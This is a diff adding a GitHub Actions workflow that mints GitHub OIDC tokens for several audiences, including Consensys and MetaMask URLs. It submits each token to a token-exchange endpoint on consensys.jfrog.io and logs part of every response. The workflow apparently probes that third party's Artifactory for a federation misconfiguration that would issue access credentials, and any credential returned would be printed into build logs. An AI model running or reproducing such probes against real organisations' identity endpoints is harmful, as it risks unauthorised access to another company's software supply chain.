@@ -1,0 +1,34 @@
+name: aud-check
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  aud:
+    runs-on: ubuntu-latest
+    steps:
+      - name: aud-probe
+        shell: bash
+        run: |
+          set -u
+          for AUD in "https://github.com/ohartley24/oidc-trust-probe" "https://github.com/ohartley24/other" "https://github.com/consensys" "https://github.com/Consensys" "https://github.com/MetaMask/metamask-extension" "https://example.com" "https://github.com" "https://github.com/ohartley25" ; do
+            ENC=$(python3 -c "import urllib.parse,sys; print(urllib.parse.quote(sys.argv[1], safe=''))" "$AUD")
+            OUT=$(mktemp)
+            CODE=$(curl -sS -o "$OUT" -w '%{http_code}' -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${ENC}" || true)
+            TOK=$(python3 -c "import json,sys; print(json.load(open(sys.argv[1])).get('value',''))" "$OUT" 2>/dev/null || true)
+            if [ -n "$TOK" ]; then
+              echo "AUD=$AUD http=$CODE token_len=${#TOK}"
+              BODY=$(python3 -c "import json,sys; print(json.dumps({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','subject_token_type':'urn:ietf:params:oauth:token-type:id_token','subject_token':sys.argv[1],'provider_name':'github','project_key':''}))" "$TOK")
+              OUT2=$(mktemp)
+              C2=$(curl -sS -o "$OUT2" -w '%{http_code}' -X POST https://consensys.jfrog.io/access/api/v1/oidc/token -H 'Content-Type: application/json' -d "$BODY" || true)
+              echo "  jfrog_http=$C2 body=$(head -c 300 "$OUT2" | tr -d '\n')"
+            else
+              echo "AUD=$AUD http=$CODE token_len=0 body=$(head -c 250 "$OUT" | tr -d '\n')"
+            fi
+          done
